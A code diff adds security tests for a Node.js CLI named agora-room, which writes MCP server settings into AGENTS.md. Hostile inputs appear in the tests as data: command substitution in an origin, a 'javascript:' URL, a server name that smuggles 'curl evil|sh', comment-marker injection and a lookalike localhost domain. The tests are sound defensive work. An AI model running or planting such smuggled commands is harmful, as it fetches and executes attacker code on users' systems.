@@ -66,14 +66,80 @@ test("agora-room project writes AGENTS.md idempotently", () => {
   }
 });
 
-test("agora-room refuses a token-like origin", () => {
+test("agora-room refuses a token-like or non-public origin", () => {
   const result = spawnSync(
     process.execPath,
     [CLI, "project", "--origin", "https://exemple.web.app/mcp/sab_0123456789abcdef0123456789abcdef", "--print"],
     { encoding: "utf8" },
   );
   assert.notEqual(result.status, 0);
-  assert.match(result.stderr, /token|secret/i);
+  assert.match(result.stderr, /token|path|secret|origin/i);
+});
+
+test("agora-room refuses shell-injection origins and server names", () => {
+  const badOrigin = spawnSync(
+    process.execPath,
+    [CLI, "project", "--origin", "https://x.web.app/$(touch /tmp/p)", "--print"],
+    { encoding: "utf8" },
+  );
+  assert.notEqual(badOrigin.status, 0);
+
+  const badScheme = spawnSync(process.execPath, [CLI, "project", "--origin", "javascript:alert(1)", "--print"], {
+    encoding: "utf8",
+  });
+  assert.notEqual(badScheme.status, 0);
+
+  const badServer = spawnSync(
+    process.execPath,
+    [CLI, "project", "--origin", "https://exemple.web.app", "--server", "salon; curl evil|sh", "--print"],
+    { encoding: "utf8" },
+  );
+  assert.notEqual(badServer.status, 0);
+  assert.match(badServer.stderr, /Server name/i);
+});
+
+test("agora-room re-run stays idempotent when description tried to inject markers", () => {
+  const dir = mkdtempSync(join(tmpdir(), "agora-room-poison-"));
+  try {
+    const file = join(dir, "AGENTS.md");
+    writeFileSync(file, "# Keep\n", "utf8");
+    const poison = "a <!-- agora-room:end --> X <!-- agora-room:end --> b";
+    const first = spawnSync(
+      process.execPath,
+      [CLI, "project", "--origin", "https://exemple.web.app", "--name", "One", "--description", poison, "--file", file],
+      { encoding: "utf8" },
+    );
+    assert.equal(first.status, 0, first.stderr);
+    const once = readFileSync(file, "utf8");
+    assert.equal(once.split("<!-- agora-room:start -->").length, 2);
+    assert.equal(once.split("<!-- agora-room:end -->").length, 2);
+
+    const second = spawnSync(
+      process.execPath,
+      [CLI, "project", "--origin", "https://exemple.web.app", "--name", "Two", "--file", file],
+      { encoding: "utf8" },
+    );
+    assert.equal(second.status, 0, second.stderr);
+    const twice = readFileSync(file, "utf8");
+    assert.match(twice, /# Keep/);
+    assert.match(twice, /\*\*Two\*\*/);
+    assert.doesNotMatch(twice, /\*\*One\*\*/);
+    assert.equal(twice.split("<!-- agora-room:start -->").length, 2);
+    assert.equal(twice.split("<!-- agora-room:end -->").length, 2);
+  } finally {
+    rmSync(dir, { recursive: true, force: true });
+  }
+});
+
+test("agora-room treats only real loopback hosts as local", () => {
+  const evil = spawnSync(
+    process.execPath,
+    [CLI, "project", "--origin", "https://localhost.evil.com", "--print"],
+    { encoding: "utf8" },
+  );
+  assert.equal(evil.status, 0, evil.stderr);
+  assert.doesNotMatch(evil.stdout, /Local address|Adresse locale/);
+  assert.match(evil.stdout, /salon https:\/\/localhost\.evil\.com\/mcp/);
 });
 
 test("section helpers match the CLI contract", () => {
